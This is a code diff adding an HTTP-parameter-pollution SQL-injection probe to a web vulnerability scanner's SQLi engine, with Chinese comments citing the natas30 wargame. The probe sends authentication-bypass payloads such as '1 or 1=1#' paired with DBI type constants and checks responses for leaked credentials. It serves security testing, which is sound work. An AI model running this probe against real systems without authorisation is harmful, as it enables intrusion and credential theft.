@@ -851,6 +851,99 @@ class SQLiEngine(BaseEngine):
             return None
         return None
 
+    # 族12(R16at, 2026-12-20): HPP 同键多值探针 —— natas-30 形态实证（靶侧 WIN：natas31 凭据泄露）。
+    # 机制：CGI param() 列表上下文把同名参数收成列表 ⇒ $dbh->quote($val, $type) 的 $type 取到
+    # 第二值（数字 1-8/12/93 = DBI SQL_* 类型常量）⇒ 数值类型跳过引号 ⇒ 第一值裸注入 SQL。
+    # 命中判据（防误报）：成功文案（win/凭据回显）或响应结构截断（SQL 错误路径）——
+    # 单独一项只在 POST 表单 + 字典/列表上下文后端上出现，误报面窄。
+    _HPP_TYPE_CONSTS = ("2", "1", "3", "4", "5", "93", "12", "6", "7", "8")
+    _HPP_INJ_PAYLOADS = ("1 or 1=1#", "1 or 1=1 --", "1' or '1'='1")
+    _HPP_WIN_WORDS = ("win!", "here is your result", "the credentials for the next level",
+                      "welcome", "logged in", "login successful")
+
+    async def _probe_hpp_multi_value(self, url, param, parsed_query, session, normal_text, deadline=None) -> Optional[Dict]:
+        """HPP 同键多值探针（natas30 形态）：同键双值 POST，第二值为 DBI 类型常量。
+
+        仅对 POST 表单的 username/password 类参数触发（GET 多值形态判据噪声大，先不接）。
+        双判据：①成功文案（win 族）②响应结构截断（内容区比基线缺尾部文案 = 错误路径分叉）。
+        ⚠️ _extract_form_fields 会跳过 password 输入框 ⇒ 本探针必须**显式补 password 字段**
+        （从 HTML 原样抓 input name，兜底 'password'），否则后端 param('password') 短路、
+        全部请求拿回表单回显零差分（R16at 直跑实证，natas30 Perl 门）。
+        """
+        if not self._detect_post_form(normal_text):
+            return None
+        if param.lower() not in ("username", "user", "login", "email", "password", "passwd", "pwd"):
+            return None
+        try:
+            action, fields = self._extract_form_fields(normal_text)
+        except Exception:
+            return None
+        if not fields:
+            return None
+        # R16at: 从 HTML 原样抓 password 输入框名（_extract_form_fields 按 type="password" 跳过）。
+        # 两类真实形态：显式 type="password"（natas30）与仅 name 含 pass 的裸输入框（natas14，无 type）。
+        pw_field = None
+        for im in re.finditer(r'<input[^>]*>', normal_text, re.I):
+            tag = im.group(0)
+            nm = re.search(r'name=["\']?([^"\' >]+)', tag, re.I)
+            if nm and ('type="password"' in tag.lower() or "type='password'" in tag.lower()
+                       or re.search(r'\bpass(word|wd)?\b', nm.group(1), re.I)):
+                pw_field = nm.group(1)
+                break
+        if pw_field is None:
+            # HTML 里确认不出 password 字段名 ⇒ 后端门(param('password'))不可满足，不发缺钥匙请求
+            # （页面可见文本 "Password:" 不算证据 —— 无 name 的输入框赌名字只会白花预算，R16at 守卫实证）。
+            return None
+        from urllib.parse import urljoin
+        post_url = urljoin(url, action) if action else url
+        import asyncio as _aio
+        try:
+            def _base_pairs(inj: Optional[str] = None, tconst: Optional[str] = None):
+                """构造请求体：list-of-tuples 保序；inj/tconst 为 None 时回单值形态。"""
+                pairs = []
+                for k, v in fields.items():
+                    pairs.append((k, inj if (k == param and inj is not None) else v))
+                    if k == param and inj is not None and tconst is not None:
+                        pairs.append((param, tconst))  # 同键第二值 = DBI 类型提示
+                # password 字段保真补位（后端门的第二把钥匙）
+                if pw_field and pw_field != param and pw_field not in dict(pairs):
+                    pairs.append((pw_field, "zzhpppw9x"))
+                return pairs
+            # 基线：乱凭证单值（字节级参照）
+            _b = await _aio.wait_for(async_post(post_url, data=_base_pairs(), session=session, timeout=8, no_retry=True), timeout=10)
+            if not (isinstance(_b, tuple) and len(_b) >= 2 and isinstance(_b[1], str)):
+                return None
+            base_len = len(_b[1])
+            base_win = any(w in _b[1].lower() for w in self._HPP_WIN_WORDS)
+            for inj in self._HPP_INJ_PAYLOADS:
+                for tconst in self._HPP_TYPE_CONSTS:
+                    if _budget_remaining(deadline) <= 0:
+                        return None
+                    _r = await _aio.wait_for(async_post(post_url, data=_base_pairs(inj, tconst), session=session, timeout=8, no_retry=True), timeout=10)
+                    if not (isinstance(_r, tuple) and len(_r) >= 2 and isinstance(_r[1], str)):
+                        continue
+                    atk_text = _r[1]
+                    atk_win = any(w in atk_text.lower() for w in self._HPP_WIN_WORDS)
+                    truncated = (0 < len(atk_text) < base_len - 50)
+                    if atk_win and not base_win:
+                        return {
+                            "url": post_url,
+                            "parameter": param,
+                            "payload": f"HPP({inj!r},{tconst})",
+                            "type": "SQL注入-认证绕过(HPP同键多值+类型提示)",
+                            "severity": "High",
+                            "engine_confidence": "高(成功文案差分: 基线无win族, HPP双值命中)",
+                            "confidence": "high",
+                            "evidence": f"同键多值 POST（{param}={inj!r} + {param}={tconst} 类型提示）命中成功文案 (基线={base_len}B 注入={len(atk_text)}B)",
+                            "method": "hpp_multi_value",
+                            "diff_ratio": 0.9,
+                        }
+                    if truncated:
+                        self.log_debug(f"[SQLi] HPP 双值响应截断（{param}={inj!r}+{tconst}）{base_len}→{len(atk_text)}B，无成功文案，不判 finding")
+        except Exception:
+            return None
+        return None
+
     # 族10: SQL truncation 常量 —— 注册/登录成功词与失败词池
     _TRUNC_CREATE_WORDS = ("was created", "created!", "registered", "user added",
                            "signup successful", "registration successful", "account created")
@@ -1019,6 +1112,11 @@ class SQLiEngine(BaseEngine):
                 if _tr:
                     self.log_info("[SQLi] SQL截断认证绕过命中 param=" + str(param))
                     return _tr
+                # 族12(R16at): HPP 同键多值探针（natas30 形态）—— 同键双值 + DBI 类型提示。
+                _hpp = await self._probe_hpp_multi_value(url, param, parsed_query, session, _normal_text, deadline=_deadline)
+                if _hpp:
+                    self.log_info("[SQLi] HPP同键多值认证绕过命中 param=" + str(param))
+                    return _hpp
             if not await self.probe_param(url, param, parsed_query, session):
                 self.log_debug(f"参数 {param} 无响应特征，跳过")
                 return None
